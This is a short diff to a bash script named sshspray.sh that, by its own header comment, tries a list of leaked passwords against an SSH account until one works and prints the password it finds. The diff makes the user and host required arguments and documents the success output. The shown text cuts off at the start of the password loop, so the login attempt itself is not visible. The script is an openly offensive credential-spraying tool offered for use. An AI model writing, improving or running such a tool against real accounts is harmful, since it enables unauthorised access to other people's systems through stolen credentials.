@@ -1,8 +1,9 @@
 #!/bin/bash
 # Try a list of leaked passwords against an SSH account until one works.
 #   sshspray.sh <user> <host> [passwordfile]
-USER=${1:-appsvc}
-HOST=${2:-10.2.2.11}
+# Prints "FOUND <user>@<host> password: <pw>" and exits 0 on success.
+USER=${1:?user}
+HOST=${2:?host}
 LIST=${3:-$HOME/passwords.txt}
 while read -r PW; do
     [ -z "$PW" ] && continue
